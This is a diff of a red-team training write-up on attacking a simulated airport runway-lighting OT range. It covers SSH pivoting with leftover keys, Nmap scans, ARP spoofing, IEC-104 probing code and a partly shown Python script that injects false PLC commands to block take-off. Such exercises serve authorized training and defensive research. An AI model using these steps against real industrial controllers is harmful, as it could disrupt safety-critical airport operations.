@@ -1,35 +1,35 @@
-# Aviation Runway Simulation System Exploit and Attack Path Introduction
+# Aviation Runway Simulation System Exploit and Attack Path Introduction [Preparation]
 
-This document is the preparation file describes a possible red-team attack-path scenario against the Aviation Runway Light Simulation OT environment (Cyber Range) for authorized testing, training, and defensive research only. We will give the step by step ideas about how to exploit the system then implement the False Command Injection Attack focus on the ABB AC500 PLC simulator's changeable memory IOA points.  
+This document is the preparation file describes one possible red-team attack-path scenario against the Aviation Runway Light Simulation OT environment (Cyber Range) for authorized testing, training, and defensive research. It will show step by step about how to exploit the system then implement the False Command Injection Attack focus on the ABB AC500 PLC simulator's changeable memory IOA points.  
 
-> Note : This document only include the attack path and scenario on the OT part. Do **not** use these procedures on production systems without explicit written permission from system owners and appropriate legal approvals.
+> **Note** : This document only include the attack path and scenario on the OT environment. Do **not** use these procedures on production systems without explicit written permission from system owners and appropriate legal approvals.
 
 [TOC]
 
 ------
 
-### Introduction
+### Attack Scenario Introduction
 
-This preparation file summarizes a staged attack path against an airport OT network with the objective of injecting false IEC-104 control commands to a runway lighting PLC (false command injection — FCI). The focus is the OT portion of the attack; supporting IT-side steps appear where relevant. The scenario centers on ABB AC500 PLCs whose changeable memory IOA points are abused to force unsafe actuator states. The network configuration and attack path is show in below diagram:
+This preparation document summarizes a multi-staged attack path against an airport OT network with the objective of injecting false IEC-104 control commands to a runway lighting PLC (false command injection — FCI). The scenario centers on several ABB AC500 PLC simulators in the system whose changeable memory IOA points are used to control the lights and indicator on the airport runway. The network configuration and attack path is show in below diagram:
 
 ![](1_CaseStudy_FCI_Img/s_02.png)
 
-The attacker follows six main steps to move from an IT network into the OT environment, discover IEC-104 devices, identify writable control points, and inject false commands to a runway light controller:
+The attack follow contents six main steps to move from an IT network into the OT environment, discover IEC-104 devices, identify PLC's changeable IOA memory points, and inject false commands to a runway light controller:
 
-- Compromise a misconfigured Tower OCC workstation
-- Network discovery (Nmap) of the Tower/OCC subnet
-- ARP spoofing to mirror/eavesdrop HMI ↔ PLC traffic
-- Analyze IEC-104 traffic to detect PLCs and memory mapping
-- Probe to find changeable IOA (CP) points on the target PLC
-- Deliver a persistent false command injection to the PLC
+- Compromise a misconfigured Tower OCC workstation in the ATC operation room.
+- Network discovery (Nmap) of the Tower/OCC operation room subnet.
+- ARP spoofing to mirror/eavesdrop the HMI ↔ PLC traffic.
+- Analyze IEC-104 traffic to detect PLCs and memory mapping.
+- Probe to find changeable IOA (CP) points on the target PLC.
+- Deliver a persistent false command injection to the PLC.
 
 
 
 ------
 
-### Step 1 — Compromise the misconfigured Tower OCC workstation
+### Step 1 — Compromise the Misconfigured Tower OCC Workstation
 
-In the attack scenario configuration, a temporary workstation was left accessible via an SSH routing rule that should have been removed after testing. The routing rule permits remote login from an IT-side host into the workstation on the Level-2 OT network. A red-team operator can leverage this misconfiguration to jump from the IT network into OT.
+In the attack scenario configuration, a temporary workstation in the tower operation room was left accessible via an SSH routing rule that should have been removed after system testing work. The misconfigured routing rule permits remote login from an IT-side host into the workstation on the Level-2 OT network. A red-team operator can leverage this misconfiguration to jump from the IT network into OT.
 
 From the IT-side host, the attacker locates the test engineer’s artifacts (e.g., shell history or private keys) to reach the workstation. Example artifacts observed on the adversary host:
 
@@ -37,19 +37,19 @@ From the IT-side host, the attacker locates the test engineer’s artifacts (e.g
 cat ~/.bash_histor
 ```
 
- SSH usage captured in logs:
+Use captured command in logs to find the ssh target and key file:
 
 ```
 ssh -i /user/testEnginer/testKey.pem testEnginer@10.107.121.5
 ```
 
-**Finding:** misconfigured routing + leftover credentials provide initial OT foothold.
+**Finding:** misconfigured routing + leftover credentials of the security careless test engineer.
 
 
 
 ------
 
-### Step 2 — Network discovery (Nmap)
+### Step 2 — Network Discovery (Nmap exploitation)
 
 From the compromised workstation the attacker performs subnet discovery to enumerate OT hosts. Example scan:
 
@@ -59,7 +59,7 @@ nmap 10.107.121.0/24
 
 **Finding**: two IP address `10.107.121.1` and `10.107.121.7`
 
-Then he use the nmap to scan the port and possible OS version of the 2 target IP addresses to identify HMI hosts (Windows) and network switches with commands:
+Then he uses the Nmap to scan the ports and possible OS version of the 2 target IP addresses to identify HMI hosts (Windows) and network switches with commands:
 
 ```
 nmap -sV 10.107.121.7
@@ -74,7 +74,7 @@ nmap -sV 10.107.121.1
 
 ### Step 3 — ARP spoofing and traffic capture
 
-With the HMI and switch IPs identified, the attacker uses an ARP-poisoning tool (e.g., Ettercap) to redirect traffic through the compromised workstation and capture packets for off-line analysis.
+With the HMI and switch IPs identified, the attacker uses an ARP-poisoning tool (e.g., Ettercap https://www.ettercap-project.org/) to redirect traffic through the compromised workstation and capture packets for off-line analysis.
 
 **Original traffic flow**
 
@@ -105,7 +105,7 @@ flowchart LR
 
 ------
 
-### Step 4 — IEC-104 packet analysis & PLC detection
+### Step 4 — IEC-104 Packet Analysis & PLC Detection
 
 The packet analysis reveals reporting patterns and station addresses consistent with multiple PLCs. The attacker builds a memory mapping inventory for the five PLCs discovered.
 
@@ -117,7 +117,7 @@ The packet analysis reveals reporting patterns and station addresses consistent 
 - **PLC04** — `air-ed-plc04-air` — IP `10.107.108.8` — Station index `14`
 - **PLC05** — `air-ed-plc05-air` — IP `10.107.108.9` — Station index `15`
 
-The attacker build 5 memory mapping  tables as shown below:
+Then the attacker build five memory mapping  tables as shown below:
 
 #### PLC01 : air-ed-plc01-air
 
@@ -125,112 +125,98 @@ The attacker build 5 memory mapping  tables as shown below:
 - **PLC type** : IEC104-PLC
 - **PLC Station Index**: 11
 
-**Airport CI State Sensor Memory Config**
+- **Airport CI State Sensor Memory Config:**
 
-Power OFF : `False` , Power ON : `True`, Measurement Point Type: `MP`
-
-| Memory Point IOA | Point Type | Memory Point Val Type |
-| ---------------- | ---------- | --------------------- |
-| `0x000001`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000002`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000003`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000004`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000005`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000006`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000007`       | MP         | `c104.Type.M_SP_NA_1` |
-|                  |            |                       |
+| Memory Point IOA | IEC104 IOA Point Type | Memory Point Val Type |
+| ---------------- | --------------------- | --------------------- |
+| `0x000001`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000002`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000003`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000004`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000005`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000006`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000007`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+|                  |                       |                       |
 
 #### PLC02: air-ed-plc02-air
 
 - **PLC IP Address**: 10.107.108.6
 - **PLC type** : IEC104-PLC
 - **PLC Station Index**: 12
+- **Airport Runway Light Power Sensor Memory Config**:
 
-**Airport Runway Light Power Sensor Memory Config**
-
-Power OFF : `False` , Power ON : `True`, Measurement Point Type: `MP`
-
-| Memory Point IOA | Point Type | Memory Point Type     |
-| ---------------- | ---------- | --------------------- |
-| `0x000001`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000002`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000003`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000004`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000005`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000006`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000007`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000008`       | MP         | `c104.Type.M_SP_NA_1` |
+| Memory Point IOA | IEC104 IOA Point Type | Memory Point Type     |
+| ---------------- | --------------------- | --------------------- |
+| `0x000001`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000002`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000003`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000004`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000005`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000006`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000007`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000008`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
 
 #### PLC03 : air-ed-plc03-air
 
 - **PLC IP Address**: 10.107.108.7
 - **PLC type** : IEC104-PLC
 - **PLC Station Index**: 13
+- **Airport Runway Light Power Sensor Memory Config**
 
-**Airport Runway Light Power Sensor Memory Config**
-
-Power OFF : `False` , Power ON : `True`, Measurement Point Type: `MP`
-
-| Memory Point IOA | Point Type | Memory Point Type     |
-| ---------------- | ---------- | --------------------- |
-| `0x000001`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000002`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000003`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000004`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000005`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000006`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000007`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000008`       | MP         | `c104.Type.M_SP_NA_1` |
+| Memory Point IOA | IEC104 IOA Point Type | Memory Point Type     |
+| ---------------- | --------------------- | --------------------- |
+| `0x000001`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000002`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000003`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000004`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000005`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000006`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000007`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000008`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
 
 #### PLC04 : air-ed-plc04-air
 
 - **PLC IP Address**: 10.107.108.8
 - **PLC type** : IEC104-PLC
 - **PLC Station Index**: 14
+- **Airport Runway Light State Sensor Memory Config**
 
-**Airport Runway Light State Sensor Memory Config**
-
-Power OFF : `False` , Power ON : `True`, Measurement Point Type: `MP`
-
-| Memory Point IOA | Point Type | Memory Point Type     |
-| ---------------- | ---------- | --------------------- |
-| `0x000001`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000002`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000003`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000004`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000005`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000006`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000007`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000008`       | MP         | `c104.Type.M_SP_NA_1` |
+| Memory Point IOA | IEC104 IOA Point Type | Memory Point Type     |
+| ---------------- | --------------------- | --------------------- |
+| `0x000001`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000002`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000003`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000004`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000005`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000006`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000007`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000008`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
 
 #### PCL05 : air-ed-plc05-air
 
 - **PLC IP Address**: 10.107.108.9
 - **PLC type** : IEC104-PLC
 - **PLC Station Index**: 15
+- **Airport Runway Light State Sensor Memory Config**
 
-**Airport Runway Light State Sensor Memory Config**
-
-Power OFF : `False` , Power ON : `True`, Measurement Point Type: `MP`
-
-| Memory Point IOA | Point Type | Memory Point Type     |
-| ---------------- | ---------- | --------------------- |
-| `0x000001`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000002`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000003`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000004`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000005`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000006`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000007`       | MP         | `c104.Type.M_SP_NA_1` |
-| `0x000008`       | MP         | `c104.Type.M_SP_NA_1` |
+| Memory Point IOA | IEC104 IOA Point Type | Memory Point Type     |
+| ---------------- | --------------------- | --------------------- |
+| `0x000001`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000002`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000003`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000004`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000005`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000006`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000007`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
+| `0x000008`       | Measurement Point     | `c104.Type.M_SP_NA_1` |
 
 
 
 ------
 
-### Step 5 — Identify changeable IOA memory points (CP)
+### Step 5 — Identify Changeable IOA Memory Points (CP)
 
-Traffic monitoring shows that PLC01 and PLC02 have frequently changing values and are likely controlling the for the runway currently in use. The attacker needs to identify which IEC-104 IOA points are *changeable* (such as controllable via CP/C_RC types) rather than read-only measurement points.
+Traffic monitoring shows that PLC01 and PLC02 have frequently changing values and they are likely controlling the runway currently in use. The attacker needs to identify which IEC-104 IOA points are *changeable* (such as controllable via CP/C_RC types) rather than read-only measurement points.
 
 The attacker installed the python c104 lib:  https://iec104-python.readthedocs.io/latest/ to build the memory points probing program then try every memory from 9 to 16777215 with every kind of IEC104 port type list in this link: https://infosys.beckhoff.com/english.php?content=../content/1033/tf6500_tc3_iec60870_5_10x/984447883.html&id=. Or use the IEC 104 communication lib in this link: https://github.com/LiuYuancheng/PLC_and_RTU_Simulator/blob/main/IEC_104_PLC_Simulator/src/iec104Comm.py
 
@@ -246,36 +232,53 @@ client.startConnection()
 ioa_list = []
 for ioa in range(9, 3000)
 	result = client.getServerPointValue(STATION_ADDR, ioa)
-	if result != None:
+	if result is not None:
 		ioa_list.append(ioa)
 ```
 
-The attacker uses an IEC-104 client library to probe IOA addresses and record any server responses that indicate writable control points. Then he record the not "None" read response IOA point address to build a attack points table as shown below:
+The attacker uses an IEC-104 client library to probe IOA addresses and record any server responses that indicate writable control points ( all the not "None" read response IOA point address) to build a attack points table as shown below:
 
 **Airport Runway Light Power Controller Memory Config**
 
-Auto Mode: `c104.Step.INVALID_0` , Manual  Power OFF :  `c104.Step.LOWER` , Manual  Power ON : `c104.Step.HIGHER`, Changeable Point Type: `CP`
-
-| Memory Point IOA | Point Type | Memory Point Type     | Init Val              |
-| ---------------- | ---------- | --------------------- | --------------------- |
-| `0x000011`       | CP         | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
-| `0x000012`       | CP         | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
-| `0x000013`       | CP         | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
-| `0x000014`       | CP         | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
-| `0x000015`       | CP         | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
-| `0x000016`       | CP         | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
-| `0x000017`       | CP         | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
-| `0x000018`       | CP         | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
+| Memory Point IOA | IEC104 IOA Point Type | Memory Point Type     | Init Val              |
+| ---------------- | --------------------- | --------------------- | --------------------- |
+| `0x000011`       | Changeable Point      | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
+| `0x000012`       | Changeable Point      | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
+| `0x000013`       | Changeable Point      | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
+| `0x000014`       | Changeable Point      | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
+| `0x000015`       | Changeable Point      | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
+| `0x000016`       | Changeable Point      | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
+| `0x000017`       | Changeable Point      | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
+| `0x000018`       | Changeable Point      | `c104.Type.C_RC_TA_1` | `c104.Step.INVALID_0` |
 
 
 
 ------
 
-### Step 6 — Implement false command injection attack
+### Step 6 — Implement False Command Injection Attack
 
-Once the changeable IOA points are identified, the attacker can script repeated writes to that address to force control changes. Below is an example to inject false light power turn on command to the PLC:
+Once the changeable IOA points are identified, the attacker can script repeated writes to that address to force control changes. Below is an example to inject false light power turn on command to the PLC01 memory address `0x000013`: 
 
-```
+```python
+import os
+import sys
+import time
+import random 
+import c104
+
+print("Current working directory is : %s" % os.getcwd())
+DIR_PATH = dirpath = os.path.dirname(os.path.abspath(__file__))
+print("Current source code location : [%s]" % dirpath)
+
+print("Test import lib: ")
+try:
+    import iec104Comm
+    from iec104Comm import M_BOOL_TYPE, M_FLOAT_TYPE, C_STEP_TYPE
+except ImportError as err:
+    print("Import error: %s" % str(err))
+    exit()
+print("- pass")
+
 #-----------------------------------------------------------------------------
 #-----------------------------------------------------------------------------
 # same station and point configuration as the server side.
@@ -298,13 +301,13 @@ while True:
 client.stopConnection()
 ```
 
-When he executed the program, the attack scrip will keep overwrite the PLC's control setting via inject the false value `c104.Step.HIGHER` to the take off holding control PLC to block the plane take off process.
+When he executed the program, the attack scrip will keep overwriting the PLC's control setting via inject the false value `c104.Step.HIGHER` to the take off holding control PLC to block the plane take off process.
 
 
 
 ------
 
-### Step 7 —  Cascading operational impact
+### Step 7 —  Cascading Operational Impact
 
 After successful false command injection against the runway light PLC can produce operational cascades:
 
